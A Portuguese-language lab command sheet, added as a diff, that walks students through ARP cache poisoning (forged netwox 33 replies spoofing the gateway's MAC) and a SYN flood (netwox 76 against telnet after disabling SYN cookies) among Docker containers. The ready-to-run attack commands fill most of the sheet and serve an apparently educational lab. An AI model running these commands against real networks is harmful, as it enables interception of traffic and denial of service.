@@ -1,0 +1,87 @@
+=====================================================================
+COMANDOS EM SEQUENCIA  - LABORATORIO 06 REDES
+=====================================================================
+
+---------------------------------------------------------------------
+PREPARACAO: ABRIR OS 3 TERMINAIS (NO SEU COMPUTADOR)
+---------------------------------------------------------------------
+
+[TERMINAL 1 - HOST]
+sudo docker exec -it machine1_host bash
+
+[TERMINAL 2 - ATACANTE]
+sudo docker exec -it machine2_atacante bash
+
+[TERMINAL 3 - VITIMA]
+sudo docker exec -it machine3_vitima bash
+
+
+=====================================================================
+TAREFA 1: ARP CACHE POISONING
+=====================================================================
+
+--- PASSO 1: Ver MAC e cache ARP vazio ---
+[TERMINAL 3 - VITIMA]
+cat /sys/class/net/eth0/address
+arp -n
+
+--- PASSO 2: Atacar com cache vazio (nao deve alterar) ---
+[TERMINAL 2 - ATACANTE]
+netwox 33 -d eth0 -a 0c:0c:0c:0c:0c:0c -b 3a:d5:dd:4e:d7:9b -c 2054 -e 2 -f 0c:0c:0c:0c:0c:0c -g "192.168.0.1" -h 3a:d5:dd:4e:d7:9b -i 192.168.0.124
+
+[TERMINAL 3 - VITIMA]
+arp -n
+
+--- PASSO 3: Dar ping para criar entrada legitima no cache ---
+[TERMINAL 3 - VITIMA]
+ping -c 2 192.168.0.1
+arp -n
+
+--- PASSO 4: Atacar novamente e confirmar envenenamento ---
+[TERMINAL 2 - ATACANTE]
+netwox 33 -d eth0 -a 0c:0c:0c:0c:0c:0c -b 3a:d5:dd:4e:d7:9b -c 2054 -e 2 -f 0c:0c:0c:0c:0c:0c -g "192.168.0.1" -h 3a:d5:dd:4e:d7:9b -i 192.168.0.124
+
+[TERMINAL 3 - VITIMA]
+arp -n
+
+
+=====================================================================
+TAREFA 2: SYN FLOODING (DoS)
+=====================================================================
+
+--- PASSO 1: Subir telnet e desabilitar protecao na vitima ---
+[TERMINAL 3 - VITIMA]
+service openbsd-inetd start
+netstat -na | grep 23
+sysctl -w net.ipv4.tcp_syncookies=0
+sysctl -w net.ipv4.tcp_max_syn_backlog=256
+
+--- PASSO 2: Testar telnet funcionando antes do ataque ---
+[TERMINAL 1 - HOST]
+telnet 192.168.0.124
+(Para sair do telnet: aperte Ctrl + ] depois digite quit e Enter)
+
+--- PASSO 3: Iniciar ataque SYN Flood ---
+[TERMINAL 2 - ATACANTE]
+netwox 76 -i 192.168.0.124 -p 23
+
+--- PASSO 4: Mostrar pacotes SYN/SYN-ACK e fila cheia na vitima ---
+[TERMINAL 3 - VITIMA]
+tcpdump -nn -i eth0 port 23 -c 15
+netstat -nat | grep SYN_RECV
+
+--- PASSO 5: Testar telnet travado (Negacao de Servico) ---
+[TERMINAL 1 - HOST]
+telnet 192.168.0.124
+(Mostre que fica travado em "Trying 192.168.0.124...", depois aperte Ctrl + C)
+
+--- PASSO 6: Parar ataque e mostrar recuperacao ---
+[TERMINAL 2 - ATACANTE]
+(apertar Ctrl + C para parar o netwox 76)
+
+[TERMINAL 1 - HOST]
+telnet 192.168.0.124
+(mostrar que voltou a conectar normalmente, depois Ctrl + ] e quit)
+
+
+//    ip -s -s neigh flush all
